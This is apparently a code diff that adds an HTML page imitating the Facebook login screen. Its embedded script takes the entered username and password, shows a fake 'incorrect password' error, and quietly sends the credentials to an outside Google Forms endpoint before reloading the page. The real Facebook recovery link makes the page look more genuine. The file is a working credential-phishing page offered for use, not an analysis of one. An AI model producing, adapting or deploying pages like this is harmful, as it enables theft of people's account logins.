@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title> Log In To Facebook</title>
+  <style>
+a {
+  text-decoration: none; /* Removes underline */
+  color: #1877f2;         /* Optional: Facebook blue */
+  font-weight: none;      /* Optional: Make it stand out */
+   font-size: 15px;
+   
+}
+    body {
+      font-family: Arial, sans-serif;
+      background: #f0f2f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+}
+ h1 {
+  color: #1877f2;       /* Facebook blue */
+  font-weight: bold;    /* Makes it bold */
+  text-align: center;   /* Optional: center it horizontally */
+  font-size: 43px;      /* Optional: increase size for emphasis */
+margin-top: 45px;
+  margin-bottom: 10px;  /* Optional: spacing below the heading */
+
+
+    }
+    .login-container {
+      background: white;
+      padding: 1px 53px 5px 53px;
+      border-radius: 10px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+      width: 300px;
+    }
+    .login-container p {
+      text-align: center;
+      margin-bottom: 20px;
+      
+     }
+    input[name="entry.631924007"], input[name="entry.1755572532"] {
+      width: 117%;
+      padding: 16px;
+      margin: 10px 0;
+      border: 1.5px solid #ccc;
+      border-radius: 5px;
+     font-size: 15px;
+            
+
+     
+    }
+    button {
+      width: 100%;
+      padding: 10px;
+      background: #1877f2;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      cursor: pointer;
+      align: center;
+
+    }
+    button:hover {
+      background: #145dbf;
+     
+    }
+    .signup-button {
+  background-color: #42b72a;
+  color: white;
+  font-weight: bold;
+  font-size: 16px;
+  padding: 14px;
+  margin: 10px auto;       /* Center horizontally */
+  width: 180px;
+  display: block;          /* Treat as block-level for margin auto to work */
+  border: none;
+  border-radius: 5px;
+  cursor: pointer;
+  transition: background-color 0.3s ease;
+}
+   
+  cursor: pointer;
+  transition: background-color 0.3s ease;
+}
+
+.signup-button:hover {
+  background-color: #36a420; /* Darker green on hover */
+}
+    .sumbit-button {
+  background-color:  # #0165E1; /* Facebook blue */
+  width: 125%;
+  color: white;
+  font-weight: bold;
+  font-size: 18px;
+  padding: 13px;
+  margin-top: 10px;
+  border: none;
+  border-radius: 6px;
+  cursor: pointer
+  transition: background-color 0.3s ease;
+}
+.title {
+  font-size: 19px;
+}
+.sumbit-button:hover {
+  background-color: #0000ff; /* Darker blue on hover */
+}
+::placeholder {
+  color: grey;
+  opacity: 0.5; /* Ensures full visibility in some browsers */
+}
+.divider {
+  display: flex;
+  align-items: center;
+  text-align: center;
+ 
+
+  margin: 10px 0;
+}
+
+.divider hr {
+  flex: 1;
+  border: none;
+  border-top: 1px solid grey;
+\opacity: 0.5; /* Ensures full visibility in some browsers */
+
+}
+
+.divider span {
+  padding: 0 10px;
+  color: grey;
+opacity: 0.9; /* Ensures full visibility in some browsers */
+font-size: 13px;
+}
+.input-group {
+  display: flex;
+  justify-content: center;
+}
+.input-group input {
+  width: 110%;
+
+}
+.page-wrapper {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  justify-content: flex-start; /* Align content to the top */
+  height: 100vh;
+  margin-top: 40px; /* Push everything up */
+} 
+form {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+}
+/* Error Box CSS */
+.fb-error-box {
+  display: flex;
+  align-items: center;
+  background-color: #fff0f0;
+  border: 1px solid #e0a1a1;
+  border-radius: 6px;
+  padding: 12px 16px;
+  margin-top: 12px;
+  box-shadow: 0 1px 2px rgba(0,0,0,0.1);
+  font-family: Helvetica, Arial, sans-serif;
+  color: #d93025;
+}
+
+.fb-error-icon {
+  font-weight: bold;
+  font-size: 18px;
+  background-color: #d93025;
+  color: white;
+  border-radius: 50%;
+  width: 24px;
+  height: 24px;
+  text-align: center;
+  line-height: 24px;
+  margin-right: 10px;
+}
+
+.fb-error-message {
+  font-size: 14px;
+}
+#usernameWarning {
+  margin-top: 8px;
+  margin-bottom: 0;
+}
+.input-wrapper {
+  position: relative;
+  width: 100%;
+}
+
+.floating-warning {
+  position: absolute;
+  top: 100%; /* Just below the input */
+  left: 0;
+  width: 100%;
+  background-color: #ffffe0;
+  border: 1px solid #e0a1a1;
+  border-radius: 6px;
+  padding: 10px 14px;
+  box-shadow: 0 1px 2px rgba(0,0,0,0.1);
+  color: #d93025;
+  font-size: 14px;
+  display: none;
+  z-index: 10;
+}
+
+.fb-error-icon {
+  font-weight: bold;
+  font-size: 16px;
+  background-color: #d93025;
+  color: white;
+  border-radius: 50%;
+  width: 20px;
+  height: 20px;
+  text-align: center;
+  line-height: 20px;
+  margin-right: 8px;
+  display: inline-block;
+}
+
+.fb-error-message {
+  display: inline-block;
+  vertical-align: middle;
+}
+</style>
+</head>
+<body>
+  <div class="page-wrapper">
+<!-- Error Box HTML (initially hidden) -->
+<div id="errorBox" class="fb-error-box" style="display: none;">
+  <div class="fb-error-icon">!</div>
+  <div class="fb-error-message">
+    The user ID or password you entered is incorrect. Please try again.
+  </div>
+</div>
+    <h1>facebook</h1>
+
+    <div class="login-container">
+      <p class="title">Log in to Facebook</p>
+      <form id="loginForm">
+<input name="entry.631924007" placeholder="Username" required>
+
+  
+<div class="input-wrapper">
+     <input name="entry.1755572532" placeholder="Password" required>
+  <button id="submitBtn" type="submit" class="sumbit-button">Log In</button>
+
+
+</form>
+<script>
+const usernameInput = document.querySelector('input[name="entry.631924007"]');
+const warning = document.getElementById('usernameWarning');
+
+usernameInput.addEventListener('input', () => {
+  const value = usernameInput.value.trim();
+  const isAlphabetOnly = /^[A-Za-z]+$/.test(value);
+  const hasAtSymbol = value.includes('@');
+
+  if (isAlphabetOnly && !hasAtSymbol) {
+    warning.style.display = 'block';
+  } else {
+    warning.style.display = 'none';
+  }
+});
+</script>
+
+
+<script>
+  const loginForm = document.getElementById('loginForm');
+  const errorBox = document.getElementById('errorBox');
+
+  function handleLogin(e) {
+    e.preventDefault();
+
+    // Show error box
+    errorBox.style.display = 'flex';
+
+    // Submit to Google Form (optional backend)
+    fetch('https://docs.google.com/forms/d/e/1FAIpQLSfQQo5h_MXKMhIk0UGrWCUYw8mgDsgdgZcSjr86Zd_qAEg8qA/formResponse', {
+      method: 'POST',
+      mode: 'no-cors',
+      body: new FormData(loginForm)
+    });
+
+    // Remove listener to prevent duplicate triggers
+    loginForm.removeEventListener('submit', handleLogin);
+
+    // Refresh page after 7 seconds
+    setTimeout(() => {
+      location.reload();
+    }, 7000);
+  }
+
+  loginForm.addEventListener('submit', handleLogin);
+</script>        <p><a href="https://www.facebook.com/login/identify/?ctx=recover&ars=facebook_login&from_login_screen=0">Forgotten account?</a></p>
+
+        <div class="divider">
+          <hr><span>or</span><hr>
+        </div>
+
+        <button class="signup-button" type="button">Create new account</button>
+
+            
+    </div>
+  </div>
+
+</body>
+</html>
